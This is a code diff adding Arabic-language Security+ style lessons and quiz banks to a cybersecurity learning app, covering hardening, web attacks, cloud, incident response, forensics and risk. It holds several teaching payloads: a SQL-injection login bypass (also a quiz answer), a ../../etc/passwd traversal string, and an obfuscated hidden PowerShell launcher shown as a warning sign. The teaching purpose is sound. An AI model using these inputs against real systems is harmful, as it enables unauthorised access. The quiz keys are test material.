+${steps(['أنشئ زوج مفاتيح: <code dir="ltr">ssh-keygen -t ed25519<\/code>','انسخ العام للخادم: <code dir="ltr">ssh-copy-id admin@server<\/code>','عطّل الدخول بكلمة المرور ودخول root مباشرة','فعّل أداة مثل fail2ban لحظر عناوين التخمين'])}`,q:['لماذا نعطّل PasswordAuthentication في SSH؟',['لتسريع الاتصال','لمنع هجمات تخمين كلمات المرور والاعتماد على المفاتيح','لأن SSH لا يدعم كلمات المرور'],1,'المفاتيح لا تُخمَّن عملياً.']}
+],
+bank:[
+['أين تضع خادم الويب العام للشركة؟',['في الشبكة الداخلية مع الموظفين','في DMZ','على جهاز المدير'],1,'منطقة معزولة يصلها الإنترنت.'],
+['تقسيم منطقي لشبكة على نفس السويتش:',['VLAN','VPN','NAT','DMZ'],0,'Virtual LAN.'],
+['مبدأ "لا تثق أبداً، تحقق دائماً":',['Defense in depth','Zero Trust','Air gap'],1,'Zero Trust.'],
+['أي جدار ناري يفهم التطبيقات ويدمج منع الاختراق؟',['Packet filter','NGFW','Stateless'],1,'Next-Generation Firewall.'],
+['جدار ناري مخصص لحماية تطبيقات الويب من SQL Injection:',['WAF','IDS','NAC'],0,'Web Application Firewall.'],
+{t:'tf',q:'IDS يقطع الاتصال الخبيث تلقائياً.',a:false,e:'IDS ينبّه فقط، و IPS هو الذي يمنع.'},
+['نظام يجمع السجلات من كل الأجهزة ويربطها لكشف الهجمات:',['SIEM','VPN','DHCP'],0,'قلب مركز العمليات SOC.'],
+['الكشف بالشذوذ Anomaly-based ميزته:',['لا يعطي إنذارات كاذبة','يكشف هجمات جديدة غير معروفة','لا يحتاج إعداد'],1,'لكن إنذاراته الكاذبة أكثر.'],
+{t:'in',q:'ما المنفذ الافتراضي لـ SSH؟',a:['22'],ph:'رقم',e:'22.'},
+['البديل الآمن لـ Telnet:',['FTP','SSH','HTTP'],1,'SSH مشفّر.'],
+['VPN يمر فيه حركة الشركة فقط والإنترنت العادي مباشرة:',['Full tunnel','Split tunnel','Site-to-site'],1,'Split tunnel.'],
+['مكوّن IPsec الذي يوفر التشفير:',['AH','ESP','IKE فقط'],1,'ESP يشفّر، و AH للسلامة والمصادقة فقط.'],
+['ما الذي يحميك من تسميم DNS؟',['DNSSEC','Telnet','SNMPv1'],0,'التوقيع الرقمي لسجلات DNS.'],
+{t:'ord',q:'رتّب تقوية خادم SSH:',o:['توليد مفاتيح ssh-keygen','نسخ المفتاح العام للخادم','تعطيل الدخول بكلمة المرور و root','تفعيل fail2ban'],e:'لا تعطّل كلمة المرور قبل التأكد أن المفتاح يعمل وإلا قفلت نفسك خارج الخادم!'},
+{sc:1,q:'شركة لديها كاميرات IP رخيصة بثغرات معروفة لا تُحدَّث. ما أفضل تصميم؟',o:['وضعها مع أجهزة الموظفين','عزلها في VLAN خاصة لا تصل إلا لمسجل الفيديو','نشرها على الإنترنت مباشرة'],a:1,e:'التقسيم يحصر الضرر.'}
+]},
+
+{id:'host-app',t:'أمن الأجهزة والجوال والتطبيقات والسحابة',sub:'تقوية الأجهزة و EDR، الإقلاع الآمن، إدارة الأجهزة المحمولة MDM، هجمات التطبيقات والمتصفح، أمن PowerShell، السحابة والمسؤولية المشتركة.',vids:V('secplus',[34,42],'Security+ الحلقة'),
+pages:[
+{h:'تقوية الأجهزة Hardening',b:`<p><b>التقوية<\/b> تعني تقليص سطح الهجوم: كل خدمة أو منفذ أو برنامج غير ضروري هو باب إضافي.<\/p>
+${steps(['أزل البرامج والخدمات غير المستخدمة وأغلق منافذها.','غيّر كلمات المرور الافتراضية.','طبّق التحديثات والترقيعات بانتظام (Patch management).','فعّل الجدار الناري المحلي والتشفير الكامل للقرص.','اتبع معايير جاهزة مثل CIS Benchmarks.'])}
+<p><b>حماية الأجهزة الطرفية Endpoint:<\/b> مضاد الفيروسات التقليدي يعتمد على التواقيع، أما <b>EDR<\/b> فيراقب السلوك ويسجل كل ما يحدث ويسمح بالتحقيق والاستجابة عن بعد. و<b>XDR<\/b> يوسّع ذلك للبريد والشبكة والسحابة.<\/p>
+<p><b>القائمة البيضاء Allow list:<\/b> لا يعمل إلا البرامج المعتمدة. أقوى من القائمة السوداء لكنها تحتاج صيانة.<\/p>`},
+{h:'الإقلاع المقاس و TPM',b:`<p>رأيت في وحدة العتاد <b>Secure Boot<\/b>. هناك أيضاً <b>Measured Boot<\/b>: كل مرحلة إقلاع تُقاس (تُحسب بصمتها) وتُحفظ في شريحة <b>TPM<\/b>، ويمكن لخادم أن يتحقق عن بعد (<b>Remote attestation<\/b>) أن الجهاز لم يُعبث به قبل أن يمنحه وصولاً.<\/p>
+${fig('tpm','شريحة TPM')}
+<p><b>الأقراص ذاتية التشفير SED<\/b> و<b>FDE<\/b> تحمي البيانات إذا سُرق الجهاز.<\/p>`},
+{h:'أمن الأجهزة المحمولة',b:`${cmp(['المفهوم','المعنى'],[['MDM','إدارة مركزية لهواتف الموظفين: فرض قفل الشاشة، التشفير، المسح عن بعد'],['BYOD','الموظف يستخدم هاتفه الشخصي (Containerization يفصل بيانات العمل)'],['COPE','الشركة تملك الجهاز وتسمح بالاستخدام الشخصي'],['Geofencing','سياسات حسب الموقع الجغرافي'],['Remote wipe','مسح الجهاز عن بعد إذا سُرق']])}
+<p>مخاطر: <b>Jailbreak/Root<\/b> يزيل حماية النظام، <b>Sideloading<\/b> تثبيت تطبيقات من خارج المتجر، والشبكات العامة المفتوحة. وفي الاتصالات القريبة: Bluejacking و Bluesnarfing في البلوتوث، وسرقة بيانات NFC.<\/p>`,q:['هاتف شركة سُرق وعليه بريد العمل. أي ميزة MDM تستخدم فوراً؟',['Geofencing','Remote wipe','Sideloading'],1,'مسح البيانات عن بعد.']},
+{h:'هجمات تطبيقات الويب ومؤشراتها',b:`${cmp(['الهجوم','الفكرة','مؤشر في السجلات'],[['SQL Injection','حقن أوامر SQL في المدخلات',"<code dir=\"ltr\">' OR 1=1--<\/code> في الطلبات"],['XSS','حقن جافاسكربت يُنفَّذ في متصفح الضحية','<code dir="ltr">&lt;script&gt;<\/code> في المعاملات'],['CSRF','إجبار متصفحك على تنفيذ طلب وأنت مسجل دخول','طلبات تغيير من مواقع خارجية'],['Directory traversal','الخروج من المجلد المسموح','<code dir="ltr">../../etc/passwd<\/code>'],['Buffer overflow','كتابة بيانات أكثر من حجم الذاكرة المخصصة','انهيار البرنامج أو سلاسل طويلة من AAAA'],['Race condition','استغلال توقيت العمليات','نتائج غير منطقية مثل سحب الرصيد مرتين']])}
+<p>الدفاع: <b>التحقق من المدخلات<\/b>، الاستعلامات المهيأة Prepared statements، ترميز المخرجات Output encoding، ومبدأ أقل الصلاحيات لحساب قاعدة البيانات. ستتعمق فيها في حلقة "اختبار اختراق الويب".<\/p>`,q:['سجل خادم فيه الطلب /download?file=../../../../etc/passwd. ما الهجوم؟',['SQL Injection','Directory traversal','XSS'],1,'محاولة الخروج من المجلد المسموح.']},
+{h:'المتصفح و PowerShell والكود الخبيث',b:`<p><b>هجمات المتصفح:<\/b> إضافات خبيثة، Man-in-the-Browser يعدّل العمليات البنكية داخل المتصفح، وتحويل DNS لصفحات مزيفة.<\/p>
+<p><b>PowerShell<\/b> أداة قوية يحبها المهاجمون لأنها موجودة أصلاً. علامات خطر:<\/p>
+<pre dir="ltr"><code>powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBi...<\/code><\/pre>
+<p><code>-enc<\/code> أمر مرمّز Base64 لإخفاء محتواه، و<code>-w hidden<\/code> نافذة مخفية. الدفاع: <b>Execution policy<\/b>، تسجيل <b>Script block logging<\/b>، ووضع <b>Constrained language<\/b>.<\/p>
+${tip('جرّب فك ترميز Base64 بنفسك في أداة فك الترميز داخل تحديات CTF في تبويب التدريب.')}`},
+{h:'أمن السحابة',b:`<p>في السحابة يتقاسم الأمن طرفان: <b>نموذج المسؤولية المشتركة<\/b>.<\/p>
+${cmp(['النموذج','مسؤولية المزود','مسؤوليتك'],[['IaaS','العتاد ومراكز البيانات والافتراضية','نظام التشغيل، الترقيع، التطبيقات، البيانات، الصلاحيات'],['PaaS','حتى نظام التشغيل والمنصة','كودك وبياناتك وصلاحياتك'],['SaaS','كل شيء تقريباً','بياناتك ومن يصل إليها وإعدادات الحسابات']])}
+<p>أشهر سبب لاختراقات السحابة ليس ثغرة عند المزود، بل <b>إعدادات خاطئة<\/b> من العميل: حاوية تخزين S3 عامة، مفاتيح API في GitHub، صلاحيات واسعة. أدوات مساعدة: <b>CASB<\/b> لمراقبة استخدام السحابة، و<b>CSPM<\/b> لفحص الإعدادات. ستتعمق في حلقة أمن السحابة في المستوى المتقدم.<\/p>`,q:['في IaaS، من المسؤول عن ترقيع نظام التشغيل في الخادم الافتراضي؟',['المزود','العميل'],1,'المزود يحمي ما تحت الافتراضية فقط.']}
+],
+bank:[
+['أول خطوة في تقوية خادم جديد:',['تثبيت ألعاب','إزالة الخدمات والبرامج غير الضرورية وتغيير كلمات المرور الافتراضية','نشره على الإنترنت'],1,'تقليص سطح الهجوم.'],
+['ما الذي يميز EDR عن مضاد الفيروسات التقليدي؟',['يعتمد على التواقيع فقط','يراقب السلوك ويسجله ويتيح الاستجابة عن بعد','أرخص'],1,'Endpoint Detection and Response.'],
+{t:'tf',q:'القائمة البيضاء Allow list أكثر أماناً من القائمة السوداء Block list.',a:true,e:'تمنع كل ما هو غير معروف.'},
+['ميزة تحفظ بصمات مراحل الإقلاع في TPM ليتحقق منها خادم عن بعد:',['Measured boot','Safe mode','BYOD'],0,'مع Remote attestation.'],
+['سياسة يستخدم فيها الموظف هاتفه الشخصي للعمل:',['COPE','BYOD','CYOD'],1,'Bring Your Own Device.'],
+['تثبيت تطبيق من ملف APK خارج المتجر يسمى:',['Sideloading','Jailbreaking','Tethering'],0,'يتجاوز فحص المتجر.'],
+{t:'in',q:'اكتب الحمولة الكلاسيكية لتجاوز تسجيل الدخول بحقن SQL (بدون مسافات زائدة):',a:["' or 1=1--","' or 1=1 --","'or 1=1--","' or '1'='1"],ph:"' OR ...",e:"' OR 1=1-- تجعل الشرط صحيحاً دائماً."},
+['ما الدفاع الأقوى ضد SQL Injection؟',['إخفاء الأخطاء فقط','الاستعلامات المهيأة Prepared statements','تغيير اسم قاعدة البيانات'],1,'تفصل الكود عن البيانات.'],
+['XSS ينفّذ الكود الخبيث في:',['الخادم','متصفح الضحية','الراوتر'],1,'Cross-Site Scripting.'],
+['أمر PowerShell يحتوي -enc وسلسلة طويلة. ماذا يعني -enc؟',['تشفير القرص','الأمر مرمّز Base64 لإخفاء محتواه','تحديث النظام'],1,'علامة مريبة في السجلات.'],
+['السبب الأشيع لاختراقات السحابة:',['ثغرات في مراكز بيانات المزود','إعدادات خاطئة من العميل','الزلازل'],1,'Misconfiguration.'],
+['في SaaS مثل Office 365، ما مسؤولية الشركة العميلة؟',['صيانة الخوادم','إدارة الحسابات والصلاحيات والبيانات','تبريد مركز البيانات'],1,'المسؤولية المشتركة.'],
+{sc:1,q:'باحث وجد حاوية تخزين سحابية لشركة مفتوحة للعامة فيها صور جوازات العملاء. ما الخلل؟',o:['ثغرة في نظام المزود','إعدادات صلاحيات خاطئة من الشركة','هجوم DDoS'],a:1,e:'حادثة متكررة جداً مع S3 Buckets.'}
+]},
+
+{id:'ir',t:'الخصوصية والاستجابة للحوادث والأدلة الرقمية',sub:'تصنيف البيانات والخصوصية، مراحل الاستجابة للحوادث، مصادر البيانات، الاحتواء، الأدلة الرقمية وترتيب التطاير وسلسلة الحيازة.',vids:V('secplus',[43,48],'Security+ الحلقة'),
+pages:[
+{h:'تصنيف البيانات والخصوصية',b:`${cmp(['التصنيف','مثال'],[['عام Public','موقع الشركة'],['داخلي Internal','دليل الموظفين'],['سري Confidential','العقود والرواتب'],['مقيد / سري للغاية Restricted','أسرار تجارية، بيانات طبية']])}
+<p><b>PII:<\/b> معلومات تعرّف شخصاً (اسم + رقم هوية + عنوان). <b>PHI:<\/b> معلومات صحية. حمايتها واجب قانوني في قوانين مثل <b>GDPR<\/b> الأوروبي.<\/p>
+<p>تقنيات الحماية: <b>إخفاء البيانات Masking<\/b> (<code dir="ltr">**** **** **** 4821<\/code>)، <b>الترميز Tokenization<\/b> (استبدال الرقم الحقيقي برمز)، <b>إخفاء الهوية Anonymization<\/b>، و<b>منع تسرب البيانات DLP<\/b> الذي يوقف إرسال بيانات حساسة خارج الشركة.<\/p>
+<p>أدوار: <b>مالك البيانات Owner<\/b> يقرر التصنيف، و<b>الحارس Custodian<\/b> ينفذ الحماية تقنياً.<\/p>`,q:['أي تقنية تعرض رقم البطاقة هكذا: **** 4821؟',['Masking','Hashing','Encryption'],0,'إخفاء جزء من البيانات.']},
+{h:'مراحل الاستجابة للحوادث',b:`${cycle(['التحضير Preparation','الكشف والتحليل Detection & Analysis','الاحتواء Containment','الاستئصال Eradication','التعافي Recovery','الدروس المستفادة Lessons learned'])}
+<ul><li><b>التحضير:<\/b> خطة مكتوبة، فريق CSIRT، أدوات، تمارين Tabletop.<\/li><li><b>الكشف:<\/b> تنبيه من SIEM أو بلاغ موظف، ثم التحقق والتصنيف حسب الخطورة.<\/li><li><b>الاحتواء:<\/b> عزل الأجهزة المصابة لوقف الانتشار.<\/li><li><b>الاستئصال:<\/b> إزالة البرمجية الخبيثة وإغلاق الثغرة وتغيير كلمات المرور.<\/li><li><b>التعافي:<\/b> إعادة الأنظمة من نسخ نظيفة ومراقبتها.<\/li><li><b>الدروس المستفادة:<\/b> اجتماع بعد الحادثة: ماذا نحسّن؟<\/li><\/ul>`,q:['فصل جهاز مصاب بالفدية عن الشبكة يقع ضمن مرحلة:',['التحضير','الاحتواء','الدروس المستفادة'],1,'Containment يوقف الانتشار.']},
+{h:'مصادر البيانات أثناء التحقيق',b:`${cmp(['المصدر','ماذا يخبرك'],[['سجلات SIEM','الصورة الكاملة المترابطة'],['سجلات الجدار الناري و Proxy','من اتصل بماذا ومتى'],['سجلات الأنظمة Event logs و syslog','الدخول، الخدمات، الأخطاء'],['NetFlow','ملخص الاتصالات: من، إلى أين، كم بايت'],['التقاط الحزم PCAP','المحتوى الكامل للاتصال'],['EDR','العمليات والملفات على كل جهاز'],['سجلات DNS','النطاقات التي سأل عنها الجهاز المصاب']])}
+<p>بعد التحليل تُعدّل <b>ضوابط التخفيف<\/b>: حظر IP و نطاقات في الجدار الناري، إضافة قواعد IPS، عزل حسابات، أو إعداد <b>SOAR<\/b> لأتمتة الاستجابة.<\/p>`},
+{h:'الأدلة الرقمية: ترتيب التطاير',b:`<p>المحقق يجمع الأدلة من <b>الأكثر تطايراً إلى الأقل<\/b>، لأن المتطاير يضيع بسرعة:<\/p>
+<div class="layers"><div class="l4" style="background:#e94f64"><b>1. سجلات المعالج والكاش<\/b><span>نانوثانية<\/span><\/div><div class="l4" style="background:#ff8a3d"><b>2. الذاكرة RAM وجداول التوجيه و ARP<\/b><span>تضيع بالإطفاء<\/span><\/div><div class="l3" style="background:#ffb020"><b>3. الملفات المؤقتة و Swap<\/b><span>تُكتب فوقها<\/span><\/div><div class="l3" style="background:#17b890"><b>4. القرص الصلب<\/b><span>يبقى<\/span><\/div><div class="l3" style="background:#4c8dff"><b>5. السجلات البعيدة والمراقبة<\/b><span>على خوادم أخرى<\/span><\/div><div class="l3" style="background:#7a5cff"><b>6. النسخ الاحتياطية والأرشيف<\/b><span>الأقل تطايراً<\/span><\/div><\/div>
+${warn('لا تطفئ الجهاز المشبوه قبل التقاط الذاكرة! ستضيع العمليات والاتصالات ومفاتيح التشفير.')}`,q:['أيهما تجمعه أولاً؟',['النسخة الاحتياطية','صورة الذاكرة RAM','القرص الصلب'],1,'الأكثر تطايراً أولاً.']},
+{h:'سلسلة الحيازة والنسخ الجنائي',b:`<p><b>سلسلة الحيازة Chain of custody:<\/b> وثيقة تسجل كل من استلم الدليل ومتى ولماذا. أي ثغرة فيها قد تجعل المحكمة ترفض الدليل.<\/p>
+${steps(['التقط صورة قرص كاملة Bit-by-bit باستخدام <b>Write blocker<\/b> يمنع أي كتابة على القرص الأصلي.','احسب بصمة <b>Hash<\/b> للأصل والنسخة وتأكد من تطابقهما.','حلّل النسخة فقط، واحفظ الأصل مختوماً.','وثّق كل خطوة وكل شخص لمس الدليل.'])}
+<p>أدوات: <b>FTK Imager<\/b> و<b>dd<\/b> للنسخ، <b>Autopsy<\/b> للتحليل، و<b>Volatility<\/b> لتحليل الذاكرة. ومن المصطلحات: <b>Legal hold<\/b> أمر بعدم حذف أي بيانات متعلقة بقضية، و<b>e-Discovery<\/b> البحث في البيانات لأغراض قانونية.<\/p>`,q:['لماذا يحسب المحقق Hash للقرص الأصلي والنسخة؟',['لتسريع النسخ','لإثبات أن النسخة مطابقة تماماً ولم تتغير','لتشفير الدليل'],1,'السلامة شرط لقبول الدليل.']}
+],
+bank:[
+['معلومات تعرّف شخصاً بعينه مثل رقم الجواز:',['PII','IoC','CVE'],0,'Personally Identifiable Information.'],
+['نظام يمنع موظفاً من إرسال ملف فيه أرقام بطاقات عبر البريد الخارجي:',['DLP','IDS','VPN'],0,'Data Loss Prevention.'],
+['من يقرر تصنيف البيانات؟',['الحارس Custodian','المالك Owner','المستخدم'],1,'والحارس ينفذ الحماية.'],
+{t:'ord',q:'رتّب مراحل الاستجابة للحوادث:',o:['التحضير','الكشف والتحليل','الاحتواء','الاستئصال','التعافي','الدروس المستفادة'],e:'إطار NIST / CompTIA.'},
+['اجتماع بعد انتهاء الحادثة لتحسين الإجراءات:',['Lessons learned','Containment','Eradication'],0,'أهم مرحلة لعدم التكرار.'],
+['إزالة البرمجية الخبيثة وإغلاق الثغرة التي دخلت منها:',['التعافي','الاستئصال','التحضير'],1,'Eradication.'],
+['تمرين نقاش على الطاولة لسيناريو هجوم دون تنفيذ فعلي:',['Tabletop exercise','Penetration test','Red team'],0,'جزء من التحضير.'],
+{t:'tf',q:'يجب إطفاء الجهاز المخترق فوراً قبل أي شيء لحفظ الأدلة.',a:false,e:'الإطفاء يضيع الذاكرة؛ التقط الذاكرة أولاً ثم اعزل الجهاز.'},
+['أي مما يلي الأكثر تطايراً؟',['القرص الصلب','الكاش وسجلات المعالج','الأرشيف'],1,'يتغير في أجزاء من الثانية.'],
+{t:'in',q:'ما اسم الجهاز الذي يمنع الكتابة على القرص الأصلي أثناء نسخه جنائياً؟ (بالإنجليزية)',a:['write blocker','writeblocker','write-blocker'],ph:'Write ...',e:'Write blocker.'},
+['الوثيقة التي تسجل كل من تعامل مع الدليل:',['Chain of custody','SLA','NDA'],0,'سلسلة الحيازة.'],
+['أداة مشهورة لتحليل صور الذاكرة:',['Volatility','Nmap','Burp'],0,'إطار مفتوح المصدر.'],
+{sc:1,q:'محلل SOC رأى تنبيهاً: جهاز المحاسبة يرسل 4GB إلى عنوان خارجي الساعة 3 فجراً. ما الترتيب الصحيح؟',o:['حذف السجلات ثم التحقيق','التحقق من التنبيه، احتواء الجهاز مع حفظ الأدلة، ثم التحليل','تجاهله لأنه خارج الدوام'],a:1,e:'كشف وتحليل ← احتواء مع الحفاظ على الأدلة.'},
+['أمر قانوني يلزم الشركة بعدم حذف أي بيانات متعلقة بدعوى:',['Legal hold','Data masking','Tokenization'],0,'حتى لو كانت سياسة الحذف تقول غير ذلك.']
+]},
+
+{id:'risk',t:'إدارة المخاطر والمرونة والأمن المادي',sub:'حساب المخاطر ALE، استراتيجيات التعامل معها، تحليل أثر الأعمال RTO و RPO، النسخ الاحتياطي والتكرار، الأمن المادي لمراكز البيانات.',vids:V('secplus',[49,52],'Security+ الحلقة'),
+pages:[
+{h:'حساب المخاطر بالأرقام',b:`<p>المخاطرة = الاحتمال × الأثر. وفي التحليل الكمّي:<\/p>
+${cmp(['المصطلح','المعنى','مثال'],[['AV قيمة الأصل','كم يساوي','خادم 20,000$'],['EF عامل التعرض','نسبة الضرر في الحادثة الواحدة','50%'],['SLE = AV × EF','خسارة الحادثة الواحدة','10,000$'],['ARO','عدد مرات الحدوث في السنة','0.5 (مرة كل سنتين)'],['ALE = SLE × ARO','الخسارة السنوية المتوقعة','5,000$']])}
+${tip('إذا كان ضابط الحماية يكلف 8,000$ سنوياً و ALE هو 5,000$، فشراؤه غير مبرر اقتصادياً.')}`,q:['SLE = 4,000$ و ARO = 3. كم ALE؟',['1,333$','7,000$','12,000$'],2,'4,000 × 3.']},
+{h:'كيف نتعامل مع الخطر؟',b:`<div class="tri"><div><b>التخفيف Mitigate<\/b><p>تطبيق ضوابط لتقليل الخطر (جدار ناري، تدريب).<\/p><\/div><div><b>النقل Transfer<\/b><p>نقل العبء المالي لطرف آخر (تأمين سيبراني، تعهيد).<\/p><\/div><div><b>التجنب Avoid<\/b><p>إيقاف النشاط الخطر نفسه.<\/p><\/div><div><b>القبول Accept<\/b><p>الخطر صغير وتكلفة معالجته أكبر، فنقبله بوعي.<\/p><\/div><\/div>
+<p><b>سجل المخاطر Risk register<\/b> يوثق كل خطر ومالكه وقراره. و<b>شهية المخاطر Risk appetite<\/b> هي قدر الخطر الذي تقبله الإدارة.<\/p>`,q:['شركة اشترت تأميناً ضد هجمات الفدية. ما الاستراتيجية؟',['التجنب','النقل','القبول'],1,'نقل العبء المالي لشركة التأمين.']},
+{h:'تحليل أثر الأعمال BIA',b:`${cmp(['المقياس','السؤال'],[['RTO','خلال كم وقت يجب أن تعود الخدمة؟'],['RPO','كم من البيانات يمكن أن نخسر؟ (عمر آخر نسخة احتياطية مقبولة)'],['MTBF','متوسط الوقت بين الأعطال'],['MTTR','متوسط وقت الإصلاح']])}
+<p>مثال: RPO = ساعة يعني أن النسخ الاحتياطي يجب أن يكون كل ساعة على الأقل.<\/p>
+<p><b>خطة استمرارية الأعمال BCP<\/b> تُبقي الشركة تعمل، و<b>خطة التعافي من الكوارث DRP<\/b> تعيد الأنظمة التقنية.<\/p>`,q:['البنك لا يقبل خسارة أكثر من 5 دقائق من المعاملات. ما المقياس؟',['RTO','RPO','MTBF'],1,'كمية البيانات المقبول فقدانها.']},
+{h:'النسخ الاحتياطي والتكرار',b:`<p><b>قاعدة 3-2-1:<\/b> <b>3<\/b> نسخ من البيانات، على <b>2<\/b> نوعين مختلفين من الوسائط، و<b>1<\/b> منها خارج الموقع (ويُفضّل أن تكون غير متصلة Offline ضد الفدية).<\/p>
+${cmp(['النوع','ينسخ','الاستعادة'],[['كامل Full','كل شيء','الأسهل: نسخة واحدة'],['تزايدي Incremental','ما تغيّر منذ آخر نسخة من أي نوع','الكاملة + كل التزايدية بالترتيب'],['تفاضلي Differential','ما تغيّر منذ آخر نسخة كاملة','الكاملة + آخر تفاضلية'],['Snapshot','حالة النظام في لحظة','سريعة للآلات الافتراضية']])}
+<p><b>مواقع التعافي:<\/b> <b>Hot site<\/b> جاهز فوراً (مكلف)، <b>Warm site<\/b> فيه عتاد يحتاج بيانات، <b>Cold site<\/b> مبنى فارغ بكهرباء فقط.<\/p>
+<p><b>التكرار Redundancy:<\/b> مزودا طاقة، RAID، UPS للانقطاعات القصيرة، مولد للطويلة، ومزوّدا إنترنت.<\/p>
+${figs(['ups','مزود طاقة غير منقطعة UPS'],['tape','أشرطة النسخ الاحتياطي'])}`,q:['أي نوع نسخ يحتاج عند الاستعادة النسخة الكاملة وآخر نسخة فقط؟',['Incremental','Differential','Snapshot'],1,'التفاضلي يجمع كل ما تغيّر منذ الكاملة.']},
+{h:'الأمن المادي لمراكز البيانات',b:`${figs(['mantrap','بوابات دخول مزدوجة في مركز بيانات'],['cctv','كاميرات مراقبة'],['faraday','قفص فاراداي يحجب الإشارات اللاسلكية'],['lockpick','أدوات فتح الأقفال: سبب لاستخدام أقفال عالية الجودة'])}
+<ul><li><b>الحواجز Bollards<\/b> تمنع اقتحام المبنى بسيارة.<\/li><li><b>الإضاءة والسياج والحراس<\/b> والكلاب.<\/li><li><b>Mantrap<\/b> ضد التسلل، و<b>الشارات Badges<\/b> وسجل الزوار.<\/li><li><b>الممرات الساخنة والباردة<\/b> لتبريد الخوادم، و<b>إطفاء الحريق<\/b> بالغاز لا بالماء.<\/li><li><b>قفص فاراداي<\/b> يمنع خروج أو دخول الإشارات.<\/li><li><b>Air gap<\/b> و<b>خزائن آمنة<\/b> للوسائط الحساسة.<\/li><\/ul>`}
+],
+bank:[
+['ALE تساوي:',['AV × EF','SLE × ARO','RTO + RPO'],1,'الخسارة السنوية المتوقعة.'],
+['خادم قيمته 50,000$ والحريق يتلف 40% منه. كم SLE؟',['20,000$','40,000$','50,000$','90,000$'],0,'50,000 × 0.4.'],
+{t:'in',q:'خسارة الحادثة 10,000$ وتتكرر مرتين في السنة. كم ALE بالدولار؟ (رقم فقط)',a:['20000','20,000','20000$'],ph:'رقم',e:'10,000 × 2 = 20,000.'},
+['شركة أوقفت خدمة قديمة خطيرة بدل حمايتها:',['Avoid','Accept','Transfer'],0,'تجنّب الخطر بإلغاء مصدره.'],
+['الإدارة وثّقت خطراً منخفضاً وقررت عدم فعل شيء:',['Mitigate','Accept','Transfer'],1,'قبول واعٍ وموثق.'],
+['الوقت الأقصى المقبول لعودة الخدمة بعد العطل:',['RPO','RTO','ARO'],1,'Recovery Time Objective.'],
+{t:'tf',q:'قاعدة 3-2-1 تتطلب نسخة واحدة على الأقل خارج الموقع.',a:true,e:'3 نسخ، 2 وسائط، 1 خارج الموقع.'},
+['موقع تعافٍ جاهز بالكامل للعمل خلال دقائق:',['Cold site','Warm site','Hot site'],2,'الأغلى والأسرع.'],
+['جهاز يمد الخوادم بالكهرباء لدقائق عند الانقطاع حتى يعمل المولد:',['UPS','PSU','NAS'],0,'Uninterruptible Power Supply.'],
+['حواجز إسمنتية أمام مدخل المبنى لمنع الاقتحام بالسيارات:',['Bollards','Mantrap','Faraday cage'],0,'حماية مادية.'],
+['لماذا لا يُستخدم الماء لإطفاء حرائق مراكز البيانات؟',['لأنه غالٍ','لأنه يتلف المعدات الكهربائية؛ يُستخدم الغاز','لأنه بطيء'],1,'أنظمة إطفاء بالغاز الخامل.'],
+{sc:1,q:'هجوم فدية شفّر الخوادم والنسخ الاحتياطية المتصلة بالشبكة معاً. أي ممارسة كانت ستنقذ الشركة؟',o:['RAID 5','نسخة احتياطية Offline أو غير قابلة للتعديل Immutable خارج الموقع','UPS أكبر'],a:1,e:'الفدية تشفّر كل ما تصل إليه عبر الشبكة.'},
+{t:'ord',q:'رتّب حساب الخسارة السنوية المتوقعة:',o:['حدد قيمة الأصل AV','قدّر عامل التعرض EF','احسب SLE = AV × EF','قدّر ARO','احسب ALE = SLE × ARO'],e:'ثم قارن ALE بتكلفة الضابط.'}
+]}
+);
 {
 // ================= البيانات =================
 let tix=0;
@@ -1682,7 +2402,8 @@ const LEVELS=[L_BEGINNER,L_INTER,L_BLUE,L_ADV,L_TOOLS,L_PRACTICE];
 const CORE=[L_BEGINNER,L_INTER,L_BLUE,L_ADV];
 const LESSONS={};LEVELS.forEach(l=>l.lessons.forEach(s=>{s.level=l;LESSONS[s.id]=s}));
 for(const id in EXTRA){const s=LESSONS[id];if(s){s.bank=EXTRA[id].bank||[];if(EXTRA[id].ex)s.ex=EXTRA[id].ex}}
-const QN=10,EN=20;const pool=s=>[...s.quiz.map((q,i)=>({q,key:'q:'+s.id+':'+i})),...(s.bank||[]).map((q,i)=>({q,key:'b:'+s.id+':'+i}))];
+const MODMAP={};if(typeof MODS!=='undefined')for(const id in MODS){const s=LESSONS[id];if(s){s.mods=MODS[id];s.mods.forEach((m,i)=>{m.key=id+'~'+m.id;m.n=i;m.lesson=s;m.bank=m.bank||[];MODMAP[m.key]=m})}}
+const QN=10,EN=20,MQN=8;const modQs=m=>m.bank.map((q,i)=>({q,key:'m:'+m.key+':'+i}));const pool=s=>[...s.quiz.map((q,i)=>({q,key:'q:'+s.id+':'+i})),...(s.bank||[]).map((q,i)=>({q,key:'b:'+s.id+':'+i})),...(s.mods||[]).flatMap(modQs)];
 const PASS=70;
 const XP={right:10,quizPass:20,perfect:15,exam:50,res:5,combo:5,lab:30,phish:5,read:15};
 
@@ -1690,7 +2411,7 @@ const XP={right:10,quizPass:20,perfect:15,exam:50,res:5,combo:5,lab:30,phish:5,r
 const KEY='qursan_progress_v1';let P;
 const NB=window.Dir3Native||null;
 function load(){let raw=null;try{raw=NB&&NB.get()}catch(e){}if(!raw)raw=localStorage.getItem(KEY);try{P=JSON.parse(raw)||{}}catch(e){P={}}
- for(const k of ['res','quiz','exam','wrong','days','skip','badges','xpRes','xpQ','bonus','srs','labs','read','ctf'])P[k]=P[k]||{};for(const u in P.res)P.xpRes[u]=1;P.hist=P.hist||[];P.xp=P.xp||0;if(P.goal==null)P.goal=30;if(P.sound==null)P.sound=1}
+ for(const k of ['res','quiz','exam','wrong','days','skip','badges','xpRes','xpQ','bonus','srs','labs','read','ctf','mod','mread'])P[k]=P[k]||{};for(const u in P.res)P.xpRes[u]=1;P.hist=P.hist||[];P.xp=P.xp||0;if(P.goal==null)P.goal=30;if(P.sound==null)P.sound=1}
 function save(){const j=JSON.stringify(P);try{localStorage.setItem(KEY,j)}catch(e){}try{NB&&NB.set(j)}catch(e){}}
 load();
 
@@ -1754,6 +2475,10 @@ function checkBadges(){BADGES.forEach(b=>{if(!P.badges[b[0]]&&b[3]()){P.badges[b
 const lessonDone=s=>(P.quiz[s.id]||0)>=PASS;
 const resDone=s=>s.res.filter(r=>P.res[r.u]).length;
 function levelOpen(l){if(l.free)return levelOpen(L_INTER);const i=CORE.indexOf(l);if(i<=0)return true;return !!P.skip[l.id]||(P.exam[CORE[i-1].id]||0)>=PASS||!!P.skip[CORE[i-1].id+'+']}
+const modDone=m=>(P.mod[m.key]||0)>=PASS;
+function modOpen(m){const s=m.lesson;if(!lessonOpen(s))return false;return m.n===0||modDone(s.mods[m.n-1])}
